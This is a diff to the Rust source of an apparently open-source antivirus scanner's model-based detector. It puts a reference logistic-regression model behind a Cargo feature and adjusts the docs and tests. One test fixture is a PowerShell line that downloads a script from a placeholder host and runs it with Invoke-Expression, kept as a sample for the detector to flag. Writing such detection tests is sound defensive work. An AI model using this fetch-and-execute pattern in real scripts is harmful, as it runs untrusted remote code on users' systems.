@@ -4,11 +4,14 @@
 //! `openav_analyzer` - to a score in `0.0..=1.0`. [`ModelDetector`] plugs that
 //! into the scanner's [`Detector`] trait.
 //!
-//! Only a small reference logistic regression is bundled: it exists so the
-//! wiring can be tested end to end, not to claim real detection quality.
-//! Larger backends are expected to be feature-gated additions. A model that
-//! returns a non-finite score is treated as absent: the detector yields no
-//! findings and never aborts a scan.
+//! No model is compiled by default: the default build contains no model or
+//! inference dependency. The `reference-model` feature adds a small logistic
+//! regression used to test the wiring end to end (it does not claim real
+//! detection quality), and larger backends are expected to be added as their
+//! own feature-gated modules with their own dependencies.
+//!
+//! A model that returns a non-finite score is treated as absent: the detector
+//! yields no findings and never aborts a scan.
 
 use openav_analyzer::{FileAnalysis, IndicatorKind, analyze_with_path};
 use openav_core::{
@@ -223,12 +226,18 @@ pub trait Model: Send + Sync + std::fmt::Debug {
 }
 
 /// A small logistic regression used as a reproducible reference model.
+///
+/// Only compiled with the `reference-model` feature. Real inference backends
+/// belong behind their own Cargo features so the default build stays free of
+/// any model or inference dependency.
+#[cfg(feature = "reference-model")]
 #[derive(Debug, Clone)]
 pub struct LogisticModel {
     weights: [f32; FEATURE_COUNT],
     bias: f32,
 }
 
+#[cfg(feature = "reference-model")]
 impl LogisticModel {
     /// Creates a model from explicit weights and bias.
     #[must_use]
@@ -288,6 +297,7 @@ impl LogisticModel {
     }
 }
 
+#[cfg(feature = "reference-model")]
 impl Model for LogisticModel {
     fn name(&self) -> &str {
         "logistic-reference"
@@ -363,6 +373,7 @@ impl<M: Model> ModelDetector<M> {
     }
 }
 
+#[cfg(feature = "reference-model")]
 impl ModelDetector<LogisticModel> {
     /// Creates a detector with the reference model and a 0.5 threshold.
     #[must_use]
@@ -410,11 +421,13 @@ impl<M: Model> Detector for ModelDetector<M> {
 mod tests {
     use std::path::Path;
 
-    use openav_core::{Detector, DetectorKind, FileScanInput};
+    #[cfg(feature = "reference-model")]
+    use openav_core::DetectorKind;
+    use openav_core::{Detector, FileScanInput};
 
-    use super::{
-        FEATURE_COUNT, FEATURE_SCHEMA, FeatureVector, LogisticModel, Model, ModelDetector,
-    };
+    #[cfg(feature = "reference-model")]
+    use super::LogisticModel;
+    use super::{FEATURE_COUNT, FEATURE_SCHEMA, FeatureVector, Model, ModelDetector};
 
     fn input<'a>(path: &'a str, header: &'a [u8]) -> FileScanInput<'a> {
         FileScanInput {
@@ -445,6 +458,7 @@ mod tests {
         assert!(a.to_array().iter().all(|v| (0.0..=1.0).contains(v)));
     }
 
+    #[cfg(feature = "reference-model")]
     #[test]
     fn clean_text_produces_no_detection() {
         let content = b"README: this file is plain documentation.\n";
@@ -452,6 +466,7 @@ mod tests {
         assert!(detector.inspect(&input("README.md", content)).is_empty());
     }
 
+    #[cfg(feature = "reference-model")]
     #[test]
     fn suspicious_script_triggers_a_model_detection() {
         let content = b"$c = New-Object Net.WebClient\n$payload = $c.DownloadString('http://example.invalid/x')\nInvoke-Expression $payload\n";
@@ -464,6 +479,7 @@ mod tests {
         assert!(detections[0].explanation.contains("script_"));
     }
 
+    #[cfg(feature = "reference-model")]
     #[test]
     fn weak_single_indicator_stays_below_threshold() {
         // A PDF with JavaScript alone is a weak signal.
@@ -489,6 +505,7 @@ mod tests {
         assert!(detections.is_empty());
     }
 
+    #[cfg(feature = "reference-model")]
     #[test]
     fn contributions_are_ordered_by_magnitude() {
         let model = LogisticModel::reference();
@@ -499,6 +516,7 @@ mod tests {
         assert!(magnitudes.windows(2).all(|w| w[0] >= w[1]));
     }
 
+    #[cfg(feature = "reference-model")]
     #[test]
     fn threshold_is_clamped() {
         let detector = ModelDetector::new(LogisticModel::reference(), 5.0);
